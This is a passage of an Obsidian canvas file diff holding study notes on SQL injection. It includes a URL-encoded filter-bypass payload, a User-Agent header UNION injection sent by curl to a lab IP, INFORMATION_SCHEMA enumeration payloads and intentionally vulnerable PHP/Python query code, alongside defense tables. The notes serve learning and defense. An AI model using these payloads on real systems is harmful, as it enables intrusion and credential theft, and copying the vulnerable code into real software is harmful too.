+      "text": "To bypass the filtering, we need to encode the input using URL encoding, which represents special characters and keywords in a way that the filter does not recognise and remove. Here is the example payload `1%27%20||%201=1%20--+`.\n\n- `%27` is the URL encoding for the single quote (').\n- `%20` is the URL encoding for a space ( ).\n- `||` represents the SQL OR operator.\n- `%3D` is the URL encoding for the equals sign (=).\n- `%2D%2D` is the URL encoding for --, which starts a comment in SQL.\n\nIn the above payload, `1'` closes the current string or value in the SQL query. For example, if the query is looking for a book name that matches 1, adding `'` closes the string, making the rest of the input part of the SQL statement. `|| 1=1` part uses the SQL `OR` operator to add a condition that is always true. This condition ensures that the query returns true for all records, bypassing the original condition that was supposed to restrict the results. Similarly, `--` starts a comment in SQL, causing the database to ignore the rest of the query. This is useful to terminate any remaining part of the query that might cause syntax errors or unwanted conditions. To ensure proper spacing, `+` add a space after the comment, ensuring that the comment is properly terminated and there are no syntax issues.",
+      "x": -6476,
+      "y": 2866,
+      "width": 1013,
+      "height": 404
+    },
+    {
+      "id": "df3136bfcec5e969",
+      "type": "text",
+      "text": "https://null-byte.wonderhowto.com/how-to/sql-injection-101-avoid-detection-bypass-defenses-0184918/",
+      "x": -5145,
+      "y": 4124,
+      "width": 825,
+      "height": 50
+    },
+    {
+      "id": "d0b91fb7b4b1b827",
+      "type": "file",
+      "file": "images/Pasted image 20261109105611.png",
+      "x": -3440,
+      "y": 1868,
+      "width": 1233,
+      "height": 1134
+    },
+    {
+      "id": "6e30f423884d3e2b",
+      "type": "file",
+      "file": "images/Pasted image 20261108195157.png",
+      "x": -5166,
+      "y": 3150,
+      "width": 1330,
+      "height": 240
+    },
+    {
+      "id": "b47320eb732e0a85",
+      "type": "file",
+      "file": "images/Pasted image 20261109110204.png",
+      "x": -6424,
+      "y": 3590,
+      "width": 909,
+      "height": 431
+    },
+    {
+      "id": "dd3474dd161b9c53",
+      "type": "text",
+      "text": "```bash\n\"OR\" word is filter out from the query\n```",
+      "x": -4809,
+      "y": 3510,
+      "width": 616,
+      "height": 80
+    },
+    {
+      "id": "cc72430fed080013",
+      "type": "text",
+      "text": "https://www.invicti.com/blog/web-security/sql-injection-cheat-sheet",
+      "x": -5145,
+      "y": 3971,
+      "width": 648,
+      "height": 50
+    },
+    {
+      "id": "306edefd1bbd3e2c",
+      "type": "text",
+      "text": "https://johnermac.github.io/notes/ewptx/sqlievasion/     Payload that can help in Evade ",
+      "x": -5145,
+      "y": 4074,
+      "width": 684,
+      "height": 50
+    },
+    {
+      "id": "27d17c63476ac2a5",
+      "type": "text",
+      "text": "https://johnermac.github.io/cve/sqli/      Working Example of SQLi",
+      "x": -5145,
+      "y": 4021,
+      "width": 540,
+      "height": 53
+    },
+    {
+      "id": "2f263103dc208a89",
+      "type": "text",
+      "text": "| Defense                                                     | Why it works against all rows                               | Example                                                                                                                                                                                                                                                                                                                |\n| ----------------------------------------------------------- | ----------------------------------------------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |\n| **Parameterized queries / prepared statements**             | Input is never parsed as SQL syntax, no matter the encoding | **Python (safe):** `cursor.execute(\"SELECT * FROM users WHERE id = %s\", (user_id,))`  <br>**vs unsafe:** `cursor.execute(f\"SELECT * FROM users WHERE id = {user_id}\")`  <br>**Java (PreparedStatement):** `PreparedStatement ps = conn.prepareStatement(\"SELECT * FROM users WHERE id = ?\"); ps.setString(1, userId);` |\n| **ORM / query builder (no raw concatenation)**              | Same reason — structurally prevents injection               | **Django ORM:** `User.objects.filter(id=user_id)` — Django escapes automatically  <br>**SQLAlchemy:** `session.query(User).filter(User.id == user_id)`  <br>**Avoid:** `User.objects.raw(f\"SELECT * FROM users WHERE id = {user_id}\")` — this reintroduces the risk                                                    |\n| **Allowlist validation on canonical (fully decoded) value** | Removes reliance on pattern-matching                        | **Python:** decode fully first, then validate against an expected pattern:  <br>`decoded = urllib.parse.unquote(user_id)`  <br>`if not re.fullmatch(r'[0-9]+', decoded): raise ValueError(\"Invalid ID\")`  <br>For a sort-column parameter: `if column not in {\"name\", \"created_at\", \"price\"}: raise ValueError`        |\n| **WAF that fully normalizes/decodes before inspecting**     | Closes the gap exploited by encoding-based bypasses         | **ModSecurity (OWASP CRS) rule concept:** normalize with `t:urlDecodeUni,t:htmlEntityDecode,t:hexDecode` transformations before matching against injection signatures, so `%2527` and `&#39;` are reduced to `'` before the rule engine checks it                                                                      |\n| **Least-privilege DB account**                              | Limits damage if a payload does get through                 | **MySQL:**  <br>`CREATE USER 'app_reader'@'%' IDENTIFIED BY 'strongpassword';`  <br>`GRANT SELECT ON appdb.* TO 'app_reader'@'%';`  <br>— no `DROP`, `DELETE`, `UPDATE`, or access to other databases, so even a successful injection is contained                                                                     |\n\n```python \n# VULNERABLE\nquery = f\"SELECT * FROM users WHERE username = '{username}' AND password = '{password}'\"\ncursor.execute(query)\n# Payload: username = admin' --   →  bypasses password check entirely\n\n# FIXED\nquery = \"SELECT * FROM users WHERE username = %s AND password = %s\"\ncursor.execute(query, (username, password))\n# The DB driver sends username/password as data, never as part of the SQL grammar —\n# so '%20OR%201=1', 0x27204F52, CHAR(39), etc. are all just inert strings here\n```",
+      "x": -3403,
+      "y": 3270,
+      "width": 1160,
+      "height": 884
+    },
+    {
+      "id": "fce07a700106e842",
+      "type": "text",
+      "text": "### HTTP Header Injection\n\nHTTP headers can carry user-controlled input that the server later uses in SQL queries. If that input isn’t sanitized, the result is SQL injection — delivered through a header rather than a URL parameter or form field.\n\nThis matters because headers are a different _trust context_ from normal input fields. A URL parameter or form field is visibly something the user typed, so developers tend to sanitize it instinctively. A header like `User-Agent` is technically just as attacker-controlled, but it’s generated automatically by the browser in normal use, so it’s easy to mistake for trusted system metadata rather than untrusted input — and that assumption is exactly what makes it a common oversight.\n\nThe most frequently targeted headers are:\n\n|Header|Why it’s commonly exploited|\n|---|---|\n|`User-Agent`|Routinely logged for analytics/diagnostics, rarely validated|\n|`Referer`|Logged for traffic/referral tracking, rarely validated|\n|`X-Forwarded-For`|Logged or used in lookups as a client IP, often trusted implicitly|\n\nBecause these headers are typically logged into a database rather than reflected immediately on the page, header-based SQLi often takes a **second-order** form: the payload is stored harmlessly at insert time, then executes later when a separate, unsanitized query reads it back — often on an internal or admin-facing page the attacker never sees directly.\n\n---\n#### Basic example\n\nSuppose a web application logs every visitor’s `User-Agent` header into a `logs` table for diagnostic/analytics purposes. This logging happens silently on **every request**, regardless of what the visitor does.\n\nA separate, internal endpoint exposes these logs **for admin/backend usage** — e.g. so developers can review browser/OS trends or debug client issues:\n\n```\nhttp://10.66.133.28/httpagent/\n```\n\nThe backend code looks like this:\n\n```php\n$userAgent = $_SERVER['HTTP_USER_AGENT'];\n$insert_sql = \"INSERT INTO logs (user_Agent) VALUES ('$userAgent')\";\n...\n$sql = \"SELECT * FROM logs WHERE user_Agent = '$userAgent'\";\n```\n\nUnder normal conditions, a visiting browser sends something like `Mozilla/5.0 (Windows NT 10.0; Win64; x64)...`, which gets logged and later rendered harmlessly on the admin’s logs page.\n\n**The problem:** because the attacker fully controls the value of their own `User-Agent` header, they can send _any string they want_ in place of a real browser signature — including SQL syntax. The admin-facing logs page, built to simply display whatever was logged, has no way of distinguishing a legitimate browser string from an injected payload. The vulnerability therefore isn’t in who _views_ the page (an admin) — it’s that the _input_ feeding that page was never validated in the first place.\n\n#### The injection\n\nThe attacker sends a crafted header instead of a real one:\n\n```\nUser-Agent: ' UNION SELECT username, password FROM user; #\n```\n\nThe `SELECT` query the admin page runs becomes:\n\n```sql\nSELECT * FROM logs WHERE user_Agent = '' UNION SELECT username, password FROM user; #'\n```\n\nThe stray quote closes the string early, the `UNION SELECT` pulls in an entirely unrelated table, and `#` comments out the rest so the query stays syntactically valid.\n\n**Result:** the next time an admin opens `/httpagent/` to review logs, the page — intended to show nothing more sensitive than browser strings — now also renders `username`/`password` values from the `user` table, planted there by the attacker’s single malicious request.\n\n#### Preparing and sending the payload\n\nTarget payload:\n\n```\n' UNION SELECT username, password FROM user; #\n```\n\nWhat each part does:\n\n- **`'`** — closes the existing string literal in the `WHERE user_Agent = '...'` clause\n- **`UNION SELECT username, password FROM user;`** — appends a second query pulling credentials from the `user` table\n- **`#`** — comments out everything after, so the trailing `'` from the original query doesn’t break syntax\n\nSent via cURL:\n\n```bash\ncurl -A \"' UNION SELECT username, password FROM user; #\" http://10.66.133.28/httpagent/\n```\n\nThe `-A` flag sets the `User-Agent` header directly from the command line — no browser or proxy required. Note the attacker doesn’t need to visit the admin page themselves; they just need their malicious request logged, and wait for the admin to view it.\n\n#### Why this is particularly dangerous\n\n- **The victim of the exploit is the admin, not the attacker’s own session.** This is a stored/second-order pattern — the payload sits dormant in `logs` until someone with higher privilege (the admin) triggers the vulnerable `SELECT`.\n- **Headers are rarely tested by default.** Scanners and manual testers typically fuzz URL parameters and form fields first, and skip headers unless specifically instructed to.\n- **Developers trust headers more than they should.** A `User-Agent` or `X-Forwarded-For` value feels like passive browser metadata, not active user input — so sanitization is often skipped entirely for these fields.\n- **The injection is invisible during normal browsing.** Nothing about the attack is visible in a browser UI; it only surfaces via a proxy like **Burp Suite** or a tool like `curl -A`.\n\n#### Column-count caveat\n\nFor `UNION SELECT` to succeed, the number of columns must match the original query’s column count. If `logs` has three columns but the payload only selects two, the query errors out. Probe the correct count first with:\n\n```\nUser-Agent: ' ORDER BY 1--\nUser-Agent: ' ORDER BY 2--\nUser-Agent: ' ORDER BY 3--    (fails → confirms 2 columns)\n```\n\n#### Defense\n\n|Defense|Why it matters here|\n|---|---|\n|Parameterized queries for **all** inputs, including headers|Headers are not special — they’re still fully attacker-controlled strings|\n|Never assume headers are “just metadata”|`User-Agent`, `Referer`, `X-Forwarded-For`, `Cookie` can all be set to arbitrary values by the client|\n|Sanitize before logging, not just before querying|The `INSERT` is the real entry point — stopping unsanitized data from ever reaching the `logs` table prevents the later `SELECT` from ever detonating|\n|Treat internal/admin-only endpoints as still exploitable|“Only admins can see this page” doesn’t reduce risk if attacker-controlled data reaches it — it just changes who the victim is|",
+      "x": -2480,
+      "y": 4983,
+      "width": 798,
+      "height": 851
+    },
+    {
+      "id": "b793c3d78002d508",
+      "type": "file",
+      "file": "images/Pasted image 20261109122739.png",
+      "x": -1554,
+      "y": 6010,
+      "width": 2037,
+      "height": 333
+    },
+    {
+      "id": "f92bdba8cd2b6f23",
+      "type": "text",
+      "text": "|Operation|What it does|Required clauses|Optional clauses|Example|Explanation|\n|---|---|---|---|---|---|\n|**SELECT** (Read)|Retrieves data|`FROM` (when reading from a table)|`WHERE`, `GROUP BY`, `ORDER BY`, `LIMIT`|`SELECT * FROM customers WHERE city = 'Surat';`|Get all columns from customers, only for rows where the city is Surat|\n|**INSERT** (Create)|Adds new data|`INTO`, `VALUES`|None|`INSERT INTO customers (name, city) VALUES ('Raj', 'Surat');`|Add a new row to customers with the name Raj and the city Surat|\n|**UPDATE** (Update)|Changes data|`SET`|`WHERE`|`UPDATE customers SET city = 'Mumbai' WHERE id = 1;`|In customers, set the city to Mumbai for the row with id 1|\n|**DELETE** (Delete)|Removes data|`FROM`|`WHERE`|`DELETE FROM customers WHERE id = 1;`|Remove the row with id 1 from customers|",
+      "x": -3040,
+      "y": -3550,
+      "width": 920,
+      "height": 360
+    },
+    {
+      "id": "990c9b48e97162d3",
+      "type": "text",
+      "text": "https://johnermac.github.io/notes/ewptx/sqli/    ",
+      "x": -6639,
+      "y": -2760,
+      "width": 419,
+      "height": 50
+    },
+    {
+      "id": "62c8e54561381b0d",
+      "type": "text",
+      "text": "https://portswigger.net/web-security/sql-injection/cheat-sheet",
+      "x": -6640,
+      "y": -2710,
+      "width": 506,
+      "height": 50
+    },
+    {
+      "id": "1ccc9fbbb5f415c6",
+      "type": "text",
+      "text": "https://www.ibm.com/think/topics/structured-query-language",
+      "x": -6640,
+      "y": -2660,
+      "width": 529,
+      "height": 50
+    },
+    {
+      "id": "5b46142e2952830e",
+      "type": "text",
+      "text": "https://blog.jooq.org/say-no-to-venn-diagrams-when-explaining-joins/",
+      "x": -6640,
+      "y": -2610,
+      "width": 590,
+      "height": 50
+    },
+    {
+      "id": "bf07ecb9bee072f8",
+      "type": "text",
+      "text": "https://learnsql.com/blog/sql-basics-cheat-sheet/",
+      "x": -6640,
+      "y": -2560,
+      "width": 420,
+      "height": 50
+    },
+    {
+      "id": "40df11fde127f403",
+      "type": "text",
+      "text": "https://aws.amazon.com/what-is/sql/",
+      "x": -6640,
+      "y": -2510,
+      "width": 326,
+      "height": 50
+    },
+    {
+      "id": "d78235e37e93b385",
+      "type": "text",
+      "text": "https://devhints.io/mysql",
+      "x": -6314,
+      "y": -2510,
+      "width": 250,
+      "height": 50
+    },
+    {
+      "id": "27173edce18da6d0",
+      "type": "text",
+      "text": "```php\n<?php\n\n// Data\n$dbhostname = 'localhost';\n$dbuser = 'root';\n$dbpassword = 'sikumy123$!';\n$dbname = 'webserver';\n\n//Create connection\n$connection = mysqli_connect($dbhostname, $dbuser, $dbpassword, $dbname);\n\n//Check if the connection was made correctly\nif (!$connection) {\n    echo mysqli_error($connection);\n    die();\n}\n\n// Book id parameter\n$input= $_GET['id'];\n\n// Query to MySQL\n$query = \"SELECT title, author, year_publication FROM books WHERE id=$input\";\n\n// Execute query\n$results = mysqli_query($connection, $query);\n\n// Check if the query was made correctly\nif (!$results) {\n    echo mysqli_error($connection);\n    die();\n}\n\necho \"<h1>Your trusted library API</h1>\";\n\n// Get and display query results. Results are stored in an array which we iterate through\nwhile ($rows = mysqli_fetch_assoc($results)) {\n\n    echo '<b>Title: </b>' . $rows['title'];\n    echo \"<br />\";\n    echo '<b>Author: </b>' . $rows['author'];\n    echo \"<br />\";\n    echo '<b>Publication Year: </b>' . $rows['year_publication'];\n    echo \"<br />\";\n}\n\n?>\n```",
+      "x": -6600,
+      "y": -1549,
+      "width": 680,
+      "height": 1200
+    },
+    {
+      "id": "a3dfda8e7e9f7e16",
+      "type": "text",
+      "text": "- **`$dbhostname = 'localhost';`** Tells the app where the database server is located. `localhost` means the database is running on the exact same physical server as the web application itself.\n    \n- **`$dbuser = 'root';`** The username used to log into the database. In MySQL/MariaDB, `root` is the highest-level administrative account (the \"superadmin\").\n    \n- **`$dbpassword = 'sikumy123$!';`** The plaintext password for that database user.\n    \n- **`$dbname = 'webserver';`** The specific database (the \"room\" from our earlier analogy) the application needs to access out of all the databases hosted on that server.",
+      "x": -4980,
+      "y": -1520,
+      "width": 821,
+      "height": 220
+    },
+    {
+      "id": "da42453d3dcaa2ee",
+      "type": "text",
+      "text": "- **`$connection = mysqli_connect($dbhostname, $dbuser, $dbpassword, $dbname);`** This line actively dials the database server. It takes the four configuration variables as inputs to attempt a login, and saves the resulting open communication line (or a failure status) into the `$connection` variable.\n    \n- **`if (!$connection) {`** The `!` symbol means \"NOT\" in PHP. This statement checks if the login attempt failed. It literally translates to: \"If there is NOT a valid connection, run the code inside these brackets.\"\n    \n- **`echo mysqli_connect_error();`** If the connection failed, this function asks the database exactly _why_ (e.g., \"Access denied for user\" or \"Connection refused\") and prints that raw error message directly to the web page.\n    \n- **`die();`** This is a built-in kill switch. Because the web application relies entirely on the database to load content, there is no point in trying to load the rest of the page if the database is unreachable. This command immediately stops the script from running any further to prevent a cascade of broken code and additional errors.",
+      "x": -4480,
+      "y": -1214,
+      "width": 940,
+      "height": 289
+    },
+    {
+      "id": "b5260037a56df68d",
+      "type": "text",
+      "text": "```javascript\nconst mysql = require('mysql2');\n\n// 1. Create connection\nconst connection = mysql.createConnection({\n  host: 'localhost',\n  user: 'root',\n  password: 'sikumy123$!',\n  database: 'webserver'\n});\n\nlet input_id = 5;\n\n// 2. Query and Fetch combined\nlet query = `SELECT title, author, year_publication FROM books WHERE id=${input_id}`;\n\nconnection.query(query, function(err, results) {\n  if (err) throw err; // Similar to your if (!$results) check\n  \n  // 3. Display results\n  results.forEach(row => {\n    console.log(`Title: ${row.title}, Author: ${row.author}, Year: ${row.year_publication}`);\n  });\n});\n```",
+      "x": -5360,
+      "y": 310,
+      "width": 800,
+      "height": 620
+    },
+    {
+      "id": "03a8bb2864c5ad2e",
+      "type": "text",
+      "text": "```python\nimport mysql.connector\n\n# 1. Create connection (Similar to mysqli_connect)\ndb = mysql.connector.connect(\n  host=\"localhost\",\n  user=\"root\",\n  password=\"sikumy123$!\",\n  database=\"webserver\"\n)\n\ncursor = db.cursor()\ninput_id = 5 # Example input\n\n# 2. Query to MySQL (Vulnerable string concatenation, just like the PHP script)\nquery = f\"SELECT title, author, year_publication FROM books WHERE id={input_id}\"\ncursor.execute(query)\n\n# 3. Get and display results (Similar to mysqli_fetch_assoc)\nresults = cursor.fetchall()\nfor row in results:\n  print(f\"Title: {row[0]}, Author: {row[1]}, Year: {row[2]}\")\n```",
+      "x": -6520,
+      "y": 330,
+      "width": 870,
+      "height": 565
+    },
+    {
+      "id": "f219f5b3e3b90f16",
+      "type": "text",
+      "text": "| DBMS                         | Full Form / Name Origin                    | Default Port                  |\n| ---------------------------- | ------------------------------------------ | ----------------------------- |\n| MySQL                        | My + SQL (Structured Query Language)       | `3306`                        |\n| PostgreSQL                   | Post-Ingres SQL                            | `5432`                        |\n| Microsoft SQL Server (MSSQL) | Microsoft Structured Query Language Server | `1433`                        |\n| Oracle Database              | Oracle Database                            | `1521`                        |\n| MariaDB                      | Maria + Database                           | `3306`                        |\n| MongoDB                      | Humongous Database                         | `27017`                       |\n| Redis                        | Remote Dictionary Server                   | `6379`                        |\n| Apache Cassandra             | Cassandra                                  | `9042`                        |\n| Elasticsearch                | Elasticsearch                              | `9200`                        |\n| SQLite                       | SQL + Lite                                 | N/A (Serverless / Local File) |\n",
+      "x": -4240,
+      "y": 410,
+      "width": 780,
+      "height": 420
+    },
+    {
+      "id": "14e280fa4f77a3d7",
+      "type": "text",
+      "text": "**What is INFORMATION_SCHEMA?**\n\n`INFORMATION_SCHEMA` is a **built-in database** that exists inside almost every relational database system (MySQL, PostgreSQL, SQL Server, Oracle uses a similar one called `ALL_TABLES`). It does not store your actual data, like customer names or orders. Instead, it stores **metadata**, which means **data about the database itself**, such as the names of all databases, tables, columns, and their data types.\n\nThink of it like a **table of contents** in a book. The book’s pages (your actual data) are in other tables, but the table of contents (`INFORMATION_SCHEMA`) tells you what chapters and sections exist, so you know where to look.\n\n---\n\n**What it contains (the important tables inside it)**\n\n|Table|What it stores|\n|---|---|\n|`SCHEMATA`|Names of all databases on the server|\n|`TABLES`|Names of all tables in each database|\n|`COLUMNS`|Names, data types, and order of all columns in each table|\n\n**Why it exists**\n\nDevelopers and database tools use it legitimately, to check what tables exist, build admin panels, or validate structure. The problem is that this same information is a **roadmap for attackers**, if they can run SQL queries against it.\n\n**How attackers abuse it**\n\nIf a website is vulnerable to SQL injection, attackers don’t just want to guess table and column names, they can **ask the database directly** using `INFORMATION_SCHEMA`. This is usually done step by step, combined with `UNION`.\n\n**Step 1: Find all database names**\n\n```sql\nSELECT schema_name FROM information_schema.schemata;\n```\n\nThis reveals every database on the server, so the attacker knows what else might be accessible.\n\n**Step 2: Find all table names in a chosen database**\n\n```sql\nSELECT table_name FROM information_schema.tables WHERE table_schema = 'shop';\n```\n\nThis lists every table inside the `shop` database, for example `customers`, `orders`, and maybe `admin_users`.\n\n**Step 3: Find all column names in a chosen table**\n\n```sql\nSELECT column_name FROM information_schema.columns WHERE table_name = 'admin_users';\n```\n\nThis reveals the exact column names, such as `username` and `password`, telling the attacker precisely what to target next.\n\n**Step 4: Extract the actual data using UNION**\n\n```sql\nSELECT username, password FROM admin_users;\n```\n\nOnce the table and column names are known, the attacker combines this with `UNION` inside the vulnerable query to pull the real data out through the website’s normal output.\n\n**Full attack example through a vulnerable URL**\n\n```\nhttp://site.com/page.php?id=-1 UNION SELECT table_name, NULL FROM information_schema.tables-- -\n```\n\nHere, the attacker forces the original query to return nothing useful (using `id=-1`), then uses `UNION` to inject a second query that pulls table names from `INFORMATION_SCHEMA` instead, displaying them wherever the page normally shows data.\n\n**Why this is dangerous**\n\nWithout `INFORMATION_SCHEMA`, an attacker would have to **guess** table and column names blindly. With it, they can map the **entire database structure** in a few queries, turning a single injection point into a complete data breach.\n\n**Defense**\n\n- Use **prepared statements (parameterized queries)** so user input can never change the query structure.\n- Apply the **principle of least privilege**, giving the database user only access to the specific tables it needs, not the whole server.\n- **Restrict or disable access** to `INFORMATION_SCHEMA` for low-privilege database accounts where possible.\n- Never show **raw database errors** to users, since error messages can accidentally reveal table or column names too.",
+      "x": -6539,
+      "y": -4550,
+      "width": 859,
+      "height": 620
+    },
+    {
+      "id": "21af297e641536cc",
+      "type": "text",
+      "text": "|Feature|**Operation (Statement)**|**Clause**|**Set Operation**|\n|---|---|---|---|\n|**Meaning**|The main action performed on the database|A part of a statement that adds details or conditions|An operator that combines the results of two or more `SELECT` queries|\n|**Purpose**|Tells the database **what to do**|Tells the database **how, where, or on which data** to do it|Tells the database **how to merge results** into one|\n|**Can it work alone?**|It is a complete statement, but usually needs at least one **required clause** (`FROM`, `INTO`, `VALUES`, `SET`) to do real work|No, it must be used inside an operation|No, it needs **two SELECT queries** on either side|\n|**Required or optional?**|Always the starting point of a query|Can be **required** (`FROM`, `SET`, `INTO`, `VALUES`) or **optional** (`WHERE`, `ORDER BY`, `LIMIT`)|Always optional, used only when you want to merge results|\n|**Examples**|`SELECT`, `INSERT`, `UPDATE`, `DELETE`|`FROM`, `WHERE`, `SET`, `ORDER BY`, `GROUP BY`, `LIMIT`|`UNION`, `UNION ALL`, `INTERSECT`, `EXCEPT`|\n|**Used with**|Works on tables|Used inside `SELECT`, `INSERT`, `UPDATE`, `DELETE`|Used between `SELECT` queries|\n|**Changes data?**|`INSERT`, `UPDATE`, `DELETE` change data; `SELECT` only reads|`SET` defines the new value, but the change is done by `UPDATE`|No, it only combines and shows results|\n|**Rules**|Must follow correct syntax|Must be placed in the correct order inside the statement|Both queries need the **same number of columns** and **compatible data types**|\n|**Sample code**|`SELECT * FROM customers;`|`UPDATE customers SET city = 'Delhi' WHERE id = 1;`|`SELECT name FROM cycling UNION SELECT name FROM skating;`|\n|**SQL injection link**|Attackers try to change or add operations (e.g., stacked `DROP`)|Attackers manipulate `WHERE` to change which rows are affected|Attackers use `UNION` to pull data from other tables|\n|**Analogy**|The **verb** in a sentence (what you do)|The **extra details** in a sentence (where, when, how)|The **“and”** that joins two sentences together|",
+      "x": -3040,
+      "y": -4475,
+      "width": 920,
+      "height": 805
+    },
+    {
+      "id": "c384bb6e7d98ce07",
+      "type": "file",
+      "file": "images/Pasted image 20261106214033.png",
+      "x": -6615,
+      "y": -6502,
+      "width": 1011,
+      "height": 439
+    },
+    {
+      "id": "097625983d1901a9",
+      "type": "file",
+      "file": "images/Pasted image 20261106205835.png",
+      "x": -4224,
+      "y": -6563,
+      "width": 950,
+      "height": 320
+    }
+  ],
+  "edges": [
+    {
+      "id": "561c6faf72ecd841",
+      "fromNode": "47749a79ec5e8c51",
+      "fromSide": "left",
+      "toNode": "1f5a76d140d8c4e4",
+      "toSide": "right",
+      "label": "Foundation"
+    },
+    {
+      "id": "d97eb77f3798e22c",
+      "fromNode": "dae8073741a4bc54",
+      "fromSide": "left",
+      "toNode": "5b18a35f4a3b5aaf",
+      "toSide": "right",
+      "label": "Bypass"
+    },
+    {
+      "id": "d90417ac75bd68fb",
+      "fromNode": "7c37c721a6660e65",
+      "fromSide": "left",
+      "toNode": "eefb8e5711c0d5d3",
+      "toSide": "right",
+      "label": "Connections"
+    },
+    {
+      "id": "41e187c1e0e6ac10",
+      "fromNode": "dae8073741a4bc54",
+      "fromSide": "bottom",
+      "toNode": "282e18ca041c0740",
+      "toSide": "top"
+    },
+    {
+      "id": "c40f9adfd06835f4",
+      "fromNode": "5f57da6a5bd25ac7",
+      "fromSide": "right",
+      "toNode": "adb6bc2496a7cd2d",
+      "toSide": "left",
+      "label": "Why Out-of-Band \nSQL Injection Always \nRequires Two Distinct \nChannels?"
+    },
+    {
+      "id": "4e10231ba4f2b87d",
+      "fromNode": "194ffe9c7321ac60",
+      "fromSide": "bottom",
+      "toNode": "5f57da6a5bd25ac7",
+      "toSide": "top"
+    },
+    {
+      "id": "386df2b3b6bf1d37",
+      "fromNode": "3de53b7f0285657e",
+      "fromSide": "right",
+      "toNode": "adb6bc2496a7cd2d",
+      "toSide": "left",
+      "label": "Why Out-of-Band \nSQL Injection Always \nRequires Two Distinct \nChannels?"
+    },
+    {
+      "id": "cb521fad4fd2fe32",
+      "fromNode": "194ffe9c7321ac60",
+      "fromSide": "right",
+      "toNode": "3de53b7f0285657e",
+      "toSide": "left",
+      "label": "Confirm Injection"
+    },
+    {
+      "id": "d47aeb0d7741be4b",
+      "fromNode": "c39e86b2cb46aeb6",
+      "fromSide": "right",
+      "toNode": "8c6613d53f8f7a6d",
+      "toSide": "left",
+      "label": "CS"
+    },
+    {
+      "id": "4fff28502e5dcd6d",
+      "fromNode": "320ea5b9209cb48e",
+      "fromSide": "right",
+      "toNode": "ecdff705921bdc6b",
+      "toSide": "left",
+      "label": "Listen"
+    },
+    {
+      "id": "a889ae312dc656ae",
+      "fromNode": "6611a59aade10bec",
+      "fromSide": "right",
+      "toNode": "f0b54be93c4eeff7",
+      "toSide": "left",
+      "label": "Get"
+    },
+    {
+      "id": "2bb0f66888c6f286",
+      "fromNode": "6611a59aade10bec",
+      "fromSide": "right",
+      "toNode": "75d452c01820dc7f",
+      "toSide": "left",
+      "label": "POST"
+    },
+    {
+      "id": "73f3fdd4c1b34667",
+      "fromNode": "6fd420af7b4a90a6",
+      "fromSide": "right",
+      "toNode": "91ab9250e73196da",
+      "toSide": "left"
+    },
+    {
+      "id": "51d11662927a723d",
+      "fromNode": "2c73653d390e6fcd",
+      "fromSide": "bottom",
+      "toNode": "3835bb5585b5612b",
+      "toSide": "top"
+    },
+    {
+      "id": "b34f99fcb7009134",
+      "fromNode": "c7b9b3e7a80998ed",
+      "fromSide": "bottom",
+      "toNode": "d573ed3179b2d24e",
+      "toSide": "top"
+    },
+    {
+      "id": "06609f0e65277741",
+      "fromNode": "2c73653d390e6fcd",
+      "fromSide": "left",
+      "toNode": "0a04138766a824df",
+      "toSide": "right",
+      "label": "Example"
+    },
+    {
+      "id": "18e8a29a23cbaa01",
+      "fromNode": "6fd420af7b4a90a6",
+      "fromSide": "right",
+      "toNode": "295149e74cb66e8f",
+      "toSide": "left",
+      "label": "Example"
+    },
+    {
+      "id": "0828fa71bb430aa1",
+      "fromNode": "2c73653d390e6fcd",
+      "fromSide": "bottom",
+      "toNode": "8aeb936eefa4c763",
+      "toSide": "top"
+    },
+    {
+      "id": "24b685746449202c",
+      "fromNode": "2c73653d390e6fcd",
+      "fromSide": "bottom",
+      "toNode": "a3fa7a2638ff922a",
+      "toSide": "top"
+    },
+    {
+      "id": "43e35a6267efa508",
+      "fromNode": "47749a79ec5e8c51",
+      "fromSide": "right",
+      "toNode": "dce3c5d0cc9f03a4",
+      "toSide": "left",
+      "label": "SQLi"
+    },
+    {
+      "id": "7e5c3c2ee3fd0dd7",
+      "fromNode": "7c37c721a6660e65",
+      "fromSide": "right",
+      "toNode": "432edc01f36c492e",
+      "toSide": "left",
+      "label": "Second Order ( SQLi )"
+    },
+    {
+      "id": "6bb1abcb37af20fc",
+      "fromNode": "7c37c721a6660e65",
+      "fromSide": "bottom",
+      "toNode": "dae8073741a4bc54",
+      "toSide": "top",
+      "label": "Bypass"
+    },
+    {
+      "id": "b1580245efe269ff",
+      "fromNode": "0e24b2d73e7f9cb0",
+      "fromSide": "bottom",
+      "toNode": "7c37c721a6660e65",
+      "toSide": "top"
+    },
+    {
+      "id": "5dbfa5baa60cb6fe",
+      "fromNode": "dae8073741a4bc54",
+      "fromSide": "right",
+      "toNode": "e86f9826ad63394d",
+      "toSide": "left",
+      "label": "OOB"
+    },
+    {
+      "id": "314dc9be28441f94",
+      "fromNode": "7f87435769cdcbfb",
+      "fromSide": "bottom",
+      "toNode": "dbe28d700170b191",
+      "toSide": "top",
+      "label": "Now Assume Attack Input this !!"
+    },
+    {
+      "id": "c8b3777daf04ca75",
+      "fromNode": "bb34aea8031a8e73",
+      "fromSide": "left",
+      "toNode": "7f87435769cdcbfb",
+      "toSide": "right",
+      "label": "Example"
+    },
+    {
+      "id": "8078b2feecad0cd3",
+      "fromNode": "9a0e9fe53682bfb8",
+      "fromSide": "bottom",
+      "toNode": "62b8a0c96e2d580c",
+      "toSide": "top",
+      "label": "Error Based"
+    },
+    {
+      "id": "339c898dcbae7261",
+      "fromNode": "9a0e9fe53682bfb8",
+      "fromSide": "bottom",
+      "toNode": "9bed6e1022ebb23f",
+      "toSide": "top",
+      "label": "UNION-based"
+    },
+    {
+      "id": "b9bffe50e693b989",
+      "fromNode": "1f5a22d9ea85c9dd",
+      "fromSide": "top",
+      "toNode": "9a0e9fe53682bfb8",
+      "toSide": "bottom",
+      "label": "In-Band"
+    },
+    {
+      "id": "ee929a7c3c36a283",
+      "fromNode": "ae7827b2b34cc15a",
+      "fromSide": "top",
+      "toNode": "7e0d22a82ccb69d5",
+      "toSide": "bottom",
+      "label": "Que?"
+    },
+    {
+      "id": "c738726fadf4656b",
+      "fromNode": "1f5a22d9ea85c9dd",
+      "fromSide": "top",
+      "toNode": "bb34aea8031a8e73",
+      "toSide": "bottom",
+      "label": "What is SQLi?"
+    },
+    {
+      "id": "e63fb56e8d6bf4fc",
+      "fromNode": "dbe28d700170b191",
+      "fromSide": "bottom",
+      "toNode": "15c45ce06778e76d",
+      "toSide": "top"
+    },
+    {
+      "id": "104e6ed905b1e098",
+      "fromNode": "9bed6e1022ebb23f",
+      "fromSide": "top",
+      "toNode": "ae7827b2b34cc15a",
+      "toSide": "bottom",
